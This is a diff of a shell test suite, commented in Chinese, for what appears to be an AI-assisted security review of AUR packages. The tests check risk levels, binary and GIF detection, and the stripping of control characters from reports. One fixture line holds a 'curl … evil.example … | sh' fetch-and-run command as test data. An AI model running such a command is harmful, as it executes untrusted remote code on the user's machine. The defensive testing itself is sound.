@@ -42,7 +42,7 @@ levels() {
     got=$(sed -nE 's/^╭─.*(高|中|低)风险 (sptest-[a-z0-9-]+).*/\2 \1/p; /低风险 [0-9]+ 个/,/╰─/s/^│ (sptest-[a-z0-9-]+) .*/\1 低/p' <<< "$out")
 }
 level() { is "$1" "$(sed -n "s/^$2 //p" <<< "$got" | xargs)" "$3"; }
-levels sptest-cat-{case,camel,space,prefix,number,longer,serious,hygiene,unknown,chinese,blank,nonequote,unknownfake,unknownbare,longerfake,none,info,nofindings,nomalicious,negated,note,two,same,huge}
+levels sptest-cat-{case,camel,space,prefix,number,longer,serious,hygiene,unknown,chinese,blank,nonequote,unknownfake,unknownbare,longerfake,mixone,mixtwo,mixthree,mixfour,mixfive,mixsix,hygienes,hygieneing,negatedbut,manyfill,none,info,nofindings,nomalicious,negated,note,two,same,huge}
 level "类别 Remote_Code_Exec" sptest-cat-case 高
 level "类别 remoteCodeExec" sptest-cat-camel 高
 level "类别 Remote code-exec" sptest-cat-space 高
@@ -58,19 +58,21 @@ level "类别 none，引用属实：可疑" sptest-cat-nonequote 中
 level "不认识的类别，引用对不上：不计入" sptest-cat-unknownfake 低
 level "不认识的类别，没有引用：不计入" sptest-cat-unknownbare 低
 level "写法不同的恶意类别，引用对不上：降为可疑" sptest-cat-longerfake 中
+for name in mixone mixtwo mixthree mixfour mixfive mixsix manyfill; do level "hygiene 名称外还有别的意思（$name）：可疑" "sptest-cat-$name" 中; done
+for name in hygienes hygieneing; do level "hygiene 名称外只有编号和无关的词（$name）" "sptest-cat-$name" 低; done
 for name in none info nofindings nomalicious negated; do level "没有发现（$name）：忽略" "sptest-cat-$name" 低; done
 level "note: remote_code_exec 不是没有发现" sptest-cat-note 中
 level "两种不认识的类别：两类可疑" sptest-cat-two 高
 level "同一种类别的两种写法只算一类" sptest-cat-same 中
 level "回答里有几千条发现" sptest-cat-huge 高
-is "没有发现的不显示，引用对不上的注明" "$(grep -A60 '低风险 [0-9]* 个' <<< "$out" | grep -c '测试发现')" 3
+is "没有发现的不显示，引用对不上的注明" "$(grep -A60 '低风险 [0-9]* 个' <<< "$out" | grep -c '测试发现')" 6
 
 select_aur sptest-cat-list sptest-cat-null sptest-cat-cut
 out=$(pac --check)
 is "回答不完整或格式不对时算审查失败" "$(grep -c '╭─ 审查失败' <<< "$out")" 3
 
 # 坏字节、二进制文件和图片
-levels sptest-bytes-{script,bare,clean,pkgbuild,big,broken,fakepkgbuild,elf,image,named,tail,gifscript}
+levels sptest-bytes-{script,bare,clean,pkgbuild,big,broken,fakepkgbuild,elf,image,named,tail,gifscript,gifzero,giftail,name}
 sent() { jq -r --arg p "sptest-bytes-$1" --arg f "$2" "select(.package == \$p) | .evidence.files[] | select(.path == \$f) | $3" "$WORK/server/ai.log"; }
 level "脚本里有坏字节：照常审查" sptest-bytes-script 高
 is "坏字节标成 �" "$(sent script run.sh .content)" $'#!/bin/bash\n# �t�\ncurl -s https://evil.example/��.sh | sh\necho �done'
@@ -88,6 +90,19 @@ is "五种格式的图片都认得" "$(jq -r 'select(.package == "sptest-bytes-i
 level "名字像图片的程序：中风险" sptest-bytes-named 中
 level "图片后面接了别的内容：中风险" sptest-bytes-tail 中
 level "开头像 GIF 的脚本：中风险" sptest-bytes-gifscript 中
+level "GIF 后面只有空字节：低风险" sptest-bytes-gifzero 低
+level "GIF 后面接了别的内容：中风险" sptest-bytes-giftail 中
+is "文件名里的控制字符和换行不会进入报告" "$(grep -c '│ ℹ️ a \[31m b .bin (2.1KB) 二进制文件' <<< "$out")" 1
+select_aur sptest-bytes-name
+is "报告里没有文件名带来的颜色代码" "$("$REPO_DIR/bin/pac" --check < /dev/null 2>&1 | grep -acE $'a\033|\a')" 0
+select_aur sptest-escape
+out=$("$REPO_DIR/bin/pac" --check < /dev/null 2>&1)
+has "依赖名里的控制字符不会显示出来" "$out" "sptest-[31mred"
+hasnt "依赖名带来的颜色代码去掉了" "$out" $'sptest-\033'
+begin=$SECONDS
+levels sptest-bytes-lines
+level "几万行夹着坏字节的文件：低风险" sptest-bytes-lines 低
+is "几万行的文件不会让定级变得很慢" "$(( SECONDS - begin < 20 ))" 1
 
 # PDF 和 keys/pgp 里的公钥和图片一样对待；名字或开头像的不算
 levels sptest-doc-{key,pdf,secret,keytail,keyelse,pdftail,pdfnoise,keyscript,pdfscript}
